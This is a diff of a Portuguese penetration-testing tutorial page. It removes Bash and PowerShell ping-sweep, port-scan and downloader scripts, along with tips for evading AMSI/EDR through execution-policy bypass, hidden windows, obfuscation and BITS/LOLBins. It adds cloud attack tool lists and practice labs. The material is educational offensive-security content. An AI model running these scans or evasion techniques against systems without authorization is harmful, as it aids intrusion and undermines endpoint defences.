-    <span class="variable"></span>#!/usr/bin/env bash</span>
-    <span class="variable"></span># ping_sweep.sh 192.168.0.1/24</span>
-    <span class="variable"></span>set -u</span>
-    <span class="variable"></span>CIDR="${1:?uso: $0 <ip>/<bits>}"</span>
-    <span class="variable"></span>IP="${CIDR%/*}"; BITS="${CIDR#*/}"</span>
-    <span class="variable"></span>[[ "$BITS" =~ ^[0-9]+$ ]] && (( BITS>=16 && BITS<=30 )) || { echo "prefixo inválido"; exit 1; }</span>
-    <span class="variable"></span>IFS=. read -r o1 o2 o3 o4 <<< "$IP"</span>
-    <span class="variable"></span>case $BITS in</span>
-    <span class="variable"></span>  24) base="$o1.$o2.$o3"; range=254; mask=4 ;;</span>
-    <span class="variable"></span>  23) base="$o1.$o2.0";   range=510; mask=3 ;;</span>
-    <span class="variable"></span>  22) base="$o1.$o2.0";   range=1022; mask=2 ;;</span>
-    <span class="variable"></span>  16) base="$o1.$o2.0";   range=65534; mask=2 ;;</span>
-    <span class="variable"></span>  *)  echo "use /16, /22, /23 ou /24"; exit 1 ;;</span>
-    <span class="variable"></span>esac</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>hosts=()</span>
-    <span class="variable"></span>if [ "$mask" = 4 ]; then</span>
-    <span class="variable"></span>  for i in $(seq 1 254); do hosts+=("$base.$i"); done</span>
-    <span class="variable"></span>else</span>
-    <span class="variable"></span>  for b in $(seq 0 255); do</span>
-    <span class="variable"></span>    for i in $(seq 1 254); do</span>
-    <span class="variable"></span>      case $mask in</span>
-    <span class="variable"></span>        3) [[ $b -ge 1 && $b -le 2 ]] && hosts+=("$o1.$o2.$b.$i") ;;</span>
-    <span class="variable"></span>        2) hosts+=("$o1.$b.$i") ;;</span>
-    <span class="variable"></span>      esac</span>
-    <span class="variable"></span>    done</span>
-    <span class="variable"></span>  done</span>
-    <span class="variable"></span>fi</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>echo "Varrendo ${#hosts[@]} hosts em $CIDR..."</span>
-    <span class="variable"></span>printf '%s\n' "${hosts[@]}" | xargs -P 64 -I{} bash -c '</span>
-    <span class="variable"></span>  ping -c1 -W1 "{}" >/dev/null 2>&1 && echo "{} UP"' | tee sweep.txt</span>
-    <span class="variable"></span>echo "Hosts ativos: $(wc -l < sweep.txt)"</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Download: https://raw.githubusercontent.com/smithbraz/scripts/refs/heads/main/bash/ping_sweep.sh</p>
-  <p style="text-align: justify;">Exemplo de Uso: ./ping_sweep.sh 192.168.0.1/24.</p>
-  <p style="text-align: justify;">Para faixas /16 grandes o loop é longo, o nmap -sn continua sendo a opção profissional.</p>
-  <div class="linha"></div>
+<section id="quinze"> 
+  <h2>15. Ferramental</h2>
+  <p style="text-align: justify;">Multi-cloud: ScoutSuite, Prowler, Steampipe, Cartography, CloudFox, nuclei (templates cloud), TruffleHog.</p>
+  <p style="text-align: justify;">AWS: Pacu, PMapper, CloudSplaining, enumerate-iam, CloudGoat.</p>
+  <p style="text-align: justify;">Azure: ROADtools, AADInternals, AzureHound/BloodHound, GraphRunner, MicroBurst, AzureGoat.</p>
+  <p style="text-align: justify;">GCP: gcp_enum, GCPBucketBrute, gcloud/gsutil, GCPGoat.</p>
+</section>
 
-  <h3>13.4 PowerShell: Ping sweep com CIDR</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable"></span># ping_sweep.ps1 192.168.1.0/24</span>
-    <span class="variable"></span>param([Parameter(Mandatory)][string]$Cidr,[int]$Batch=200,[int]$Timeout=1000)</span>
-    <span class="variable"></span>$ip,$bits = $Cidr -split '/'; $bits = [int]$bits</span>
-    <span class="variable"></span>if ($bits -lt 16 -or $bits -gt 30) { throw 'use prefixo /16 a /30' }</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>$o = $ip.Split('.')</span>
-    <span class="variable"></span>$base = ([uint64]$o[0] -shl 24) -bor ([uint64]$o[1] -shl 16) -bor ([uint64]$o[2] -shl 8) -bor [uint64]$o[3]</span>
-    <span class="variable"></span>$hostbits = 32 - $bits</span>
-    <span class="variable"></span>$mask = ([uint64]1 -shl $hostbits) - 1</span>
-    <span class="variable"></span>$net  = $base -band ([uint64]::MaxValue -bxor $mask)</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>$cur  = $net + 1</span>
-    <span class="variable"></span>$last = $net + $mask - 1</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>while ($cur -le $last) {</span>
-    <span class="variable"></span>    $end = [uint64][Math]::Min(uint64, $last)</span>
-    <span class="variable"></span>    $jobs = @()</span>
-    <span class="variable"></span>    for ($a = $cur; $a -le $end; $a++) {</span>
-    <span class="variable"></span>        $t = '{0}.{1}.{2}.{3}' -f (($a -shr 24) -band 255), (($a -shr 16) -band 255), (($a -shr 8) -band 255), ($a -band 255)</span>
-    <span class="variable"></span>        $p = New-Object Net.NetworkInformation.Ping</span>
-    <span class="variable"></span>        $jobs += [pscustomobject]@{ IP = $t; P = $p; T = $p.SendPingAsync($t, $Timeout) </span>
-    <span class="variable"></span>}</span>
-    <span class="variable"></span>    }</span>
-    <span class="variable"></span>    foreach ($j in $jobs) {</span>
-    <span class="variable"></span>        try { if ($j.T.Wait($Timeout + 500) -and $j.T.Result.Status -eq 'Success') { "$($j.IP) UP" } } catch {}</span>
-    <span class="variable"></span>        $j.P.Dispose()</span>
-    <span class="variable"></span>    }</span>
-    <span class="variable"></span>    $cur = $end + 1</span>
-    <span class="variable"></span>}</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Download: https://raw.githubusercontent.com/smithbraz/scripts/refs/heads/main/powershell/ping_sweep.ps1</p>
-  <p style="text-align: justify;">Exemplo de Uso: powershell -ep bypass -File .\ping_sweep.ps1 192.168.1.0/24</p>
-  <p style="text-align: justify;">ForEach-Object -Parallel exige PS 7. No PS 5.1, use Start-Job ou um loop simples com Test-Connection.</p>
-  <div class="linha"></div>
-
-  <h3>13.5 Bash: Port scanner (65535)</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable"></span>#!/usr/bin/env bash</span>
-    <span class="variable"></span># port_scan.sh 192.168.0.1 [porta|inicio-fim]</span>
-    <span class="variable"></span>set -u</span>
-    <span class="variable"></span>TARGET="${1:?uso: $0 <ip> [porta|inicio-fim]}"</span>
-    <span class="variable"></span>PORTS="${2:-1-65535}"</span>
-    <span class="variable"></span>TIMEOUT="${TIMEOUT:-1}"</span>
-    <span class="variable"></span>PARALLEL="${PARALLEL:-300}"</span>
-    <span class="variable"></span>OUT="scan_${TARGET}.txt"</span>
-    <span class="variable"></span> </span>
-    <span class="variable"></span>if [[ "$PORTS" =~ ^([0-9]+)-([0-9]+)$ ]]; then</span>
-    <span class="variable"></span>  P_START="${BASH_REMATCH[1]}"; P_END="${BASH_REMATCH[2]}"</span>
-    <span class="variable"></span>elif [[ "$PORTS" =~ ^[0-9]+$ ]]; then</span>
-    <span class="variable"></span>  P_START="$PORTS"; P_END="$PORTS"</span>
-    <span class="variable"></span>else</span>
-    <span class="variable"></span>  echo "faixa invalida: $PORTS (use 80 ou 1-1024)" >&2; exit 1</span>
-    <span class="variable"></span>fi</span>
-    <span class="variable"></span>(( P_START >= 1 && P_END <= 65535 && P_START <= P_END )) || { echo "portas fora de 1-65535" >&2; exit 1; }</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>if command -v nc >/dev/null 2>&1; then</span>
-    <span class="variable"></span>  scan() { nc -z -w "$TIMEOUT" "$TARGET" "$1" 2>/dev/null && echo "$1"; }</span>
-    <span class="variable"></span>else</span>
-    <span class="variable"></span>  scan() { timeout "$TIMEOUT" bash -c 'exec 3<>"/dev/tcp/$1/$2"' _ "$TARGET" "$1" 2>/dev/null && echo "$1"; }</span>
-    <span class="variable"></span>fi</span>
-    <span class="variable"></span>if ! export -f scan 2>/dev/null; then</span>
-    <span class="variable"></span>  echo "falha ao exportar a funcao (bash muito antigo?)" >&2; exit 1</span>
-    <span class="variable"></span>fi</span>
-    <span class="variable"></span>export TARGET TIMEOUT</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>echo "Escaneando $TARGET portas $P_START-$P_END (paralelismo $PARALLEL, timeout ${TIMEOUT}s)..."</span>
-    <span class="variable"></span>: > "$OUT"</span>
-    <span class="variable"></span>seq "$P_START" "$P_END" \</span>
-    <span class="variable"></span>  | xargs -P "$PARALLEL" -n1 bash -c 'scan "$@"' _ \</span>
-    <span class="variable"></span>  | sort -n | tee "$OUT"</span>
-    <span class="variable"></span>echo "Abertas: $(wc -l < "$OUT")"</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Download: https://raw.githubusercontent.com/smithbraz/scripts/refs/heads/main/bash/port_scan.sh</p>
-  <p style="text-align: justify;">Exemplo de Uso: ./port_scan.sh 192.168.0.1</p>
-  <p style="text-align: justify;">Você pode ajustar o paralelismo e o timeout de acordo com a sua intenção de ser mais furtivo ou ser mais rápido.</p>
-  <div class="linha"></div>
-      
-
-  <h3>13.6 PowerShell: Port scanner (65535)</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable"></span># port_scan51.ps1 192.168.2.1 [-Banner]</span>
-    <span class="variable"></span>param(</span>
-    <span class="variable"></span>  [Parameter(Mandatory)][string]$Target,</span>
-    <span class="variable"></span>  [int]$Timeout = 400,</span>
-    <span class="variable"></span>  [int]$Batch   = 200,</span>
-    <span class="variable"></span>  [switch]$Banner</span>
-    <span class="variable"></span>)</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>$enc = [Text.Encoding]::ASCII</span>
-    <span class="variable"></span>$out = "scan_$Target.txt"</span>
-    <span class="variable"></span>Set-Content -Path $out -Value $null</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>function Get-Banner($client) {</span>
-    <span class="variable"></span>  try {</span>
-    <span class="variable"></span>    $s = $client.GetStream(); $s.ReadTimeout = 300</span>
-    <span class="variable"></span>    $b = New-Object byte[] 256</span>
-    <span class="variable"></span>    $n = $s.Read($b, 0, 256)</span>
-    <span class="variable"></span>    if ($n -gt 0) { ([Text.Encoding]::ASCII.GetString($b, 0, $n) -replace '[^\x20-\x7E]', '.').Trim() }</span>
-    <span class="variable"></span>  } catch {}</span>
-    <span class="variable"></span>}</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>Write-Host "Escaneando $Target 1-65535 (timeout ${Timeout}ms, lote $Batch)..."</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>for ($start = 1; $start -le 65535; $start += $Batch) {</span>
-    <span class="variable"></span>  $end = [Math]::Min($start + $Batch - 1, 65535)</span>
-    <span class="variable"></span>  $set = @()</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>  for ($p = $start; $p -le $end; $p++) {</span>
-    <span class="variable"></span>    $c = New-Object Net.Sockets.TcpClient</span>
-    <span class="variable"></span>    try { $t = $c.ConnectAsync($Target, $p) } catch { $c.Dispose(); continue }</span>
-    <span class="variable"></span>    $set += [pscustomobject]@{ Port = $p; C = $c; T = $t }</span>
-    <span class="variable"></span>  }</span>
-    <span class="variable"> </span> </span>
-    <span class="variable"></span>  foreach ($x in $set) {</span>
-    <span class="variable"></span>    try {</span>
-    <span class="variable"></span>      if ($x.T.Wait($Timeout) -and $x.T.Result) {</span>
-    <span class="variable"></span>        $line = "$($x.Port)"</span>
-    <span class="variable"></span>        if ($Banner) {</span>
-    <span class="variable"></span>          $b = Get-Banner $x.C</span>
-    <span class="variable"></span>          if ($b) { $line = "$($x.Port)`t$b" }</span>
-    <span class="variable"></span>        }</span>
-    <span class="variable"></span>        Write-Host $line -ForegroundColor Green</span>
-    <span class="variable"></span>        Add-Content -Path $out -Value $line</span>
-    <span class="variable"></span>      }</span>
-    <span class="variable"></span>    } catch {}</span>
-    <span class="variable"></span>    $x.C.Dispose()</span>
-    <span class="variable"></span>  }</span>
-    <span class="variable"></span>}</span>
-    <span class="variable"></span>Write-Host "Abertas: $((Get-Content $out | Measure-Object).Count)"</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Download: https://raw.githubusercontent.com/smithbraz/scripts/refs/heads/main/powershell/port_scan.ps1</p>
-  <p style="text-align: justify;">Exemplo de Uso: powershell -ep bypass -File .\port_scan.ps1 192.168.0.1</p>
-  <div class="linha"></div>
-
-  <h3>13.7 Bash: Downloader</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable"></span>#!/usr/bin/env bash</span>
-    <span class="variable"># downloader.sh <https://www.google.com/robots.txt> [destino]</span></span>
-    <span class="variable"></span>set -u</span>
-    <span class="variable"></span>URL="${1:?uso: $0 <url> [destino]}"</span>
-    <span class="variable"></span>DEST="${2:-$(basename "${URL%%\?*}")}"</span>
-    <span class="variable"></span>echo "[*] Baixando $URL -> $DEST"</span>
-    <span class="variable"></span>if command -v curl >/dev/null 2>&1; then</span>
-    <span class="variable"></span>  curl -fsSL --retry 2 -o "$DEST" "$URL"</span>
-    <span class="variable"></span>elif command -v wget >/dev/null 2>&1; then</span>
-    <span class="variable"></span>  wget -q --tries=2 -O "$DEST" "$URL"</span>
-    <span class="variable"></span>else</span>
-    <span class="variable"></span>  echo "curl/wget ausentes"; exit 1</span>
-    <span class="variable"></span>fi</span>
-    <span class="variable"></span>[ -s "$DEST" ] && echo "[+] OK: $(wc -c < "$DEST") bytes" || { echo "[-] falha"; exit 1; }</span>
-  </code></pre>
-  </div>
-  <p style="text-align: justify;">Download: https://raw.githubusercontent.com/smithbraz/scripts/refs/heads/main/bash/downloader.sh</p>
-  <p style="text-align: justify;">Exemplo de Uso: ./downloader.sh https://www.google.com/robots.txt /tmp/robots.txt</p>
-  <div class="linha"></div>
-
-  <h3>PowerShell: Downloader</h3>
-  <div class="code-box">
-  <pre><code>
-    <span class="variable"></span># downloader.ps1 <https://www.google.com/robots.txt> [destino]</span>
-    <span class="variable"></span>param([Parameter(Mandatory)][string]$Url,[string]$Dest = (Split-Path $Url -Leaf))</span>
-    <span class="variable"></span>Write-Host "[*] Baixando $Url -> $Dest"</span>
-    <span class="variable"></span>try {</span>
-    <span class="variable"></span>  Invoke-WebRequest -Uri $Url -OutFile $Dest -UseBasicParsing -MaximumRetryCount 2</span>
-    <span class="variable"></span>  Write-Host "[+] OK: $((Get-Item $Dest).Length) bytes"</span>
-    <span class="variable"></span>} catch {</span>
-    <span class="variable"></span>  # fallback: BITS (LOLBin, funciona onde IWR é bloqueado)</span>
-    <span class="variable"></span>  Start-BitsTransfer -Source $Url -Destination $Dest</span>
-    <span class="variable"></span>  Write-Host "[+] OK via BITS"</span>
-    <span class="variable"></span>}</span>
-  </code></pre>
-  </div>  
-  <p style="text-align: justify;">Download: https://raw.githubusercontent.com/smithbraz/scripts/refs/heads/main/powershell/downloader.ps1</p>
-  <p style="text-align: justify;">Exemplo de Uso: powershell -ep bypass -File .\downloader.ps1 https://www.google.com/robots.txt robots.txt</p>
+<section id="deseseis"> 
+  <h2>16. Como você treina isso (de graça)</h2>
+  <ul>
+    <li style="text-align: justify;">flaws.cloud e flaws2.cloud (AWS, didático e gratuito).</li>
+    <li style="text-align: justify;">CloudGoat e IAM Vulnerable — laboratórios de escalação.</li>
+    <li style="text-align: justify;">AzureGoat, GCPGoat, DVCA (Damn Vulnerable Cloud Application).</li>
+    <li style="text-align: justify;">Contas free tier + Terraform: quebre o que você mesmo construiu.</li>
+    <li style="text-align: justify;">Caminhos de cloud no HackTheBox e TryHackMe.</li>
+    <li style="text-align: justify;">Certificações que realmente ensinam: AWS SAA/Security Specialty, AZ-500, GCP ACE. Elas te dão vocabulário de IAM e IAM é o campo de batalha.</li>
+  </ul>
 </section>
   
 <section id="conclusion">
   <h2>Notas finais de operação</h2>
-  <ul>
-    <li style="text-align: justify;">Reduza ruído: prefira -q//f, limite threads (500 no bash, 200 no PS) e evite loops que saturam o alvo;</li>
-    <li style="text-align: justify;">Salve evidência: tee no bash e Tee-Object no PS mantêm cópia para o relatório sem interromper o fluxo;</li>
-    <li style="text-align: justify;">Escape correto: no PS, -Encoding utf8 evita quebras em acentos; no cmd, ^ protege caracteres especiais;</li>
-    <li style="text-align: justify;">AMSI/EDR: se scripts forem bloqueados, teste powershell -ep bypass -nop -w hidden -c "...", ofusque, ou desça para o cmd + LOLBins; e</li>
-    <li style="text-align: justify;">Ferramentas maduras: os scripts acima são a base; em produção, nmap, ffuf, rustscan, PowerView e Certify entregam muito mais — mas só fazem sentido para quem entende o que há por baixo.</li>
-  </ul>
-  <p style="text-align: justify;">O terminal não é um atalho para o exploit; é onde o operador pensa. Domine os três ambientes, escreva seus próprios scripts e trate cada comando como um ativo reutilizável.</p>
+  <p style="text-align: justify;">O erro de quem está começando é importar o modelo mental de rede: procurar porta aberta, CVE, shell. Em nuvem, o ataque é uma sequência de chamadas de API legítimas com permissões que ninguém deveria ter dado. A pergunta não é "qual serviço está exposto", é "qual identidade está exposta, para onde ela leva, e quem perceberia".</p>
+  <p style="text-align: justify;">Domine IAM das três nuvens antes de dominar ferramenta. Ferramenta sem modelo mental só gera JSON que você não sabe ler.</p>
 </section>
   
 <section>
